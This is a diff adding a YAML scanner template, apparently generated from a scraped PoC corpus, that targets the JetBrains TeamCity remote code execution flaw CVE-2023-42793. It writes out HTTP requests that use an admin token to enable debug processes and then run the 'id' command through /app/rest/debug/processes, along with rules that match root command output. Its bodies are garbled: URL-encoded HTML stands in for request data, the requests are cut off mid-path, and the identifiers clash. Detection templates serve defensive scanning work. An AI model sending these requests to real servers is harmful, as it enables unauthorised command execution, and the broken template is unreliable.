@@ -1,0 +1,140 @@
+Id:
+VulnIde: 'vuln-Tss-6850'
+Name: 'Jetbrains_Teamcity_远程代码执行漏洞_CVE_2023_42793-151'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/admin/dataDir.html?action=edit&fileName=config%2Finternal.properties&content=rest.debug.processes.enable=true'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/89.0.4389.114 Safari/537.36
+      Authorization: Bearer [管理员token]
+      Content-Type: application/x-www-form-urlencoded
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/app/rest/debug/processes?exePath=id&parms=-a'
+    Headers: |-
+      Authorization: Bearer eyJ0eXAiOiAiVENWMiJ9.MjFfTWxGODVqLXdTMmNfRjRldk9pMXNQSk1B.MTg1YTZlYzQtMDJlZi00NzljLWFhOWYtMmJiODYzYTYzODNj
+    PostData: |-
+      %3C/pre%3E
+      # Jetbrains_Teamcity_远程代码执行漏洞_CVE_2023_42793
+      漏洞类型: RCE
+      涉及版本: 未知
+      利用路径: /app/rest/debug/processes
+      详情
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Jetbrains_Teamcity_远程代码执行漏洞_CVE_2023_42793-151
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EJetbrains_Teamcity_远程代码执行漏洞_CVE_2023_42793%3C/h1%3E
+  %3Cp%3E漏洞类型: RCE%3Cbr%3E
+  涉及版本: 未知%3Cbr%3E
+  利用路径: /app/rest/debug/processes%3Cbr%3E
+  详情%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EDELETE /app/rest/users/id:1/tokens/RPC2 HTTP/1.1
+  Host: 
+  Content-Type: application/x-www-form-urlencoded
+  POST /app/rest/users/id:1/tokens/RPC2 HTTP/1.1
+  POST /admin/dataDir.html?action=edit&fileName=config%2Finternal.properties&content=rest.debug.processes.enable=true HTTP/1.1
+  Host: 
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/89.0.4389.114 Safari/537.36
+  Connection: close
+  Authorization: Bearer [管理员token]
+  Content-Type: application/x-www-form-urlencoded
+  Accept-Encoding: gzip, deflate, br
+  Content-Length: 0
+  POST /admin/dataDir.html?action=edit&fileName=config%2Finternal.properties&content=rest.debug.processes.enable=true HTTP/1.1
+  Host: 
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/89.0.4389.114 Safari/537.36
+  Connection: close
+  Authorization: Bearer [管理员token]
+  Content-Type: application/x-www-form-urlencoded
+  Accept-Encoding: gzip, deflate, br
+  Content-Length: 0
+  POST /app/rest/debug/processes?exePath=i
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-16285）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=116285
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Jetbrains_Teamcity_远程代码执行漏洞_CVE_2023_42793-151
+    Description: |
+      【语料描述】Jetbrains_Teamcity_远程代码执行漏洞_CVE_2023_42793-151
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EJetbrains_Teamcity_远程代码执行漏洞_CVE_2023_42793%3C/h1%3E
+      %3Cp%3E漏洞类型: RCE%3Cbr%3E
+      涉及版本: 未知%3Cbr%3E
+      利用路径: /app/rest/debug/processes%3Cbr%3E
+      详情%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EDELETE /app/rest/users/id:1/tokens/RPC2 HTTP/1.1
+      Host: 
+      Content-Type: application/x-www-form-urlencoded
+      POST /app/rest/users/id:1/tokens/RPC2 HTTP/1.1
+      POST /admin/dataDir.html?action=edit&fileName=config%2Finternal.properties&content=rest.debug.processes.enable=true HTTP/1.1
+      Host: 
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/89.0.4389.114 Safari/537.36
+      Connection: close
+      Authorization: Bearer [管理员token]
+      Content-Type: application/x-www-form-urlencoded
+      Accept-Encoding: gzip, deflate, br
+      Content-Length: 0
+      POST /admin/dataDir.html?action=edit&fileName=config%2Finternal.properties&content=rest.debug.processes.enable=true HTTP/1.1
+      Host: 
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/89.0.4389.114 Safari/537.36
+      Connection: close
+      Authorization: Bearer [管理员token]
+      Content-Type: application/x-www-form-urlencoded
+      Accept-Encoding: gzip, deflate, br
+      Content-Length: 0
+      POST /app/rest/debug/processes?exePath=i
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-16285）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-16285)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-16285). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
